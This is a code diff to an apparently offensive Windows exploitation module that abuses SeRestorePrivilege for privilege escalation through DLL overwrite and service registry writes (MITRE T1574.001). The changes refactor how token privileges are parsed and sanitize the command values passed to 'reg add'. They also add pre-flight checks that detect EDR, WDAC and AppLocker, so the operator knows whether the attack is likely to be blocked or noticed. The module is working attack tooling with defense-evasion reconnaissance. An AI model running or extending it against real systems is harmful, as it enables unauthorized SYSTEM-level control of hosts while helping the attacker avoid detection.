@@ -25,6 +25,7 @@ MITRE ATT&CK: T1574.001 (Hijack Execution Flow: DLL Search Order Hijacking)
 
 from __future__ import annotations
 
+import logging
 import re
 from datetime import UTC, datetime
 from typing import Any
@@ -43,6 +44,14 @@ from winxploit.core.module_result import (
     CheckResult,
     ModuleResult,
 )
+from winxploit.utils.defense_check import (
+    check_applocker_status,
+    check_edr_presence,
+    check_wdac_status,
+)
+from winxploit.utils.locale import parse_whoami_priv, sanitize_command_arg
+
+logger = logging.getLogger(__name__)
 
 # ---------------------------------------------------------------------------
 # Constants
@@ -150,12 +159,15 @@ class SeRestoreAbuse(BaseModule):
                     details="Unable to enumerate token privileges",
                 )
 
-            state = self._parse_privilege_state(stdout, "SeRestorePrivilege")
-            if state is None:
+            privs = parse_whoami_priv(stdout)
+            priv_match = next(
+                (p for p in privs if p.name == "SeRestorePrivilege"), None
+            )
+            if priv_match is None:
                 return CheckResult.not_vulnerable(
                     details="SeRestorePrivilege is not present in the current token",
                 )
-            if state.lower() != "enabled":
+            if not priv_match.enabled:
                 return CheckResult(
                     vulnerable=True,
                     confidence=0.5,
@@ -199,10 +211,16 @@ class SeRestoreAbuse(BaseModule):
                     output="\n".join(output_lines),
                 )
 
-            state = self._parse_privilege_state(stdout, "SeRestorePrivilege")
-            if state is None or state.lower() != "enabled":
+            privs = parse_whoami_priv(stdout)
+            priv_match = next(
+                (p for p in privs if p.name == "SeRestorePrivilege"), None
+            )
+            if priv_match is None or not priv_match.enabled:
                 return ModuleResult.failure(
-                    error=f"SeRestorePrivilege is not enabled (state={state!r})",
+                    error=(
+                        f"SeRestorePrivilege is not enabled "
+                        f"(present={priv_match is not None})"
+                    ),
                     output="\n".join(output_lines),
                 )
             output_lines.append("[+] SeRestorePrivilege is Enabled")
@@ -283,15 +301,73 @@ class SeRestoreAbuse(BaseModule):
             and self._registry_value_name
             and self._original_registry_value is not None
         ):
+            try:
+                safe_original = sanitize_command_arg(self._original_registry_value)
+            except ValueError:
+                logger.warning(
+                    "Original registry value failed sanitization, "
+                    "skipping registry restore to prevent injection"
+                )
+                return False
             _, _, rc = await self._exec(
                 session,
                 f'reg add "{self._registry_key}" /v {self._registry_value_name} '
-                f'/t REG_EXPAND_SZ /d "{self._original_registry_value}" /f',
+                f'/t REG_EXPAND_SZ /d "{safe_original}" /f',
             )
             if rc != 0:
                 success = False
 
         return success
+
+    async def pre_flight_checks(self, session: Any) -> list[str]:
+        """Check for EDR, WDAC, and AppLocker before exploitation.
+
+        File/DLL overwrite and registry modification are heavily monitored
+        operations that EDR products and WDAC/AppLocker will detect or block.
+        """
+        warnings: list[str] = []
+
+        # Check for EDR/AV products
+        try:
+            edr_products = await check_edr_presence(session)
+            if edr_products:
+                warnings.append(
+                    f"EDR/AV detected: {', '.join(edr_products)}. "
+                    "File overwrite and registry modification operations "
+                    "are likely to be detected and may trigger alerts."
+                )
+        except Exception:
+            pass
+
+        # Check WDAC (blocks unsigned binaries from executing)
+        try:
+            wdac_active = await check_wdac_status(session)
+            if wdac_active:
+                warnings.append(
+                    "WDAC (Windows Defender Application Control) is ENFORCING. "
+                    "Replaced DLLs or binaries may be blocked from executing "
+                    "if they are not signed or do not match CI policy."
+                )
+        except Exception:
+            pass
+
+        # Check AppLocker
+        try:
+            applocker_enabled, applocker_rules = await check_applocker_status(
+                session
+            )
+            if applocker_enabled:
+                rule_summary = ", ".join(
+                    f"{k}={v}" for k, v in applocker_rules.items()
+                )
+                warnings.append(
+                    f"AppLocker is ENFORCING (rules: {rule_summary}). "
+                    "Payload execution may be blocked by DLL or Exe rules."
+                )
+        except Exception:
+            pass
+
+        return warnings
 
     # ======================================================================
     # Method implementations
@@ -438,6 +514,15 @@ class SeRestoreAbuse(BaseModule):
         if not command:
             return {"success": False, "error": "COMMAND is required for registry_write"}, artifacts
 
+        # Sanitize COMMAND to prevent injection into reg add
+        try:
+            safe_command = sanitize_command_arg(command)
+        except ValueError as exc:
+            return {
+                "success": False,
+                "error": f"COMMAND contains unsafe characters: {exc}",
+            }, artifacts
+
         # The target_key should be a service name or registry path
         # Normalize to a registry path if just a service name
         reg_key = f"HKLM\\System\\CurrentControlSet\\Services\\{target_key}" if "\\" not in target_key else target_key
@@ -468,7 +553,7 @@ class SeRestoreAbuse(BaseModule):
         stdout, stderr, rc = await self._exec(
             session,
             f'reg add "{reg_key}" /v {value_name} /t REG_EXPAND_SZ '
-            f'/d "{command}" /f',
+            f'/d "{safe_command}" /f',
         )
 
         if rc != 0:
@@ -511,13 +596,3 @@ class SeRestoreAbuse(BaseModule):
             )
         return (str(result) if result else "", "", 0)
 
-    @staticmethod
-    def _parse_privilege_state(whoami_output: str, privilege: str) -> str | None:
-        """Return the state string for *privilege* or ``None`` if absent."""
-        for line in whoami_output.splitlines():
-            stripped = line.strip()
-            if stripped.startswith(privilege):
-                parts = stripped.split()
-                if len(parts) >= 2:
-                    return parts[-1]
-        return None
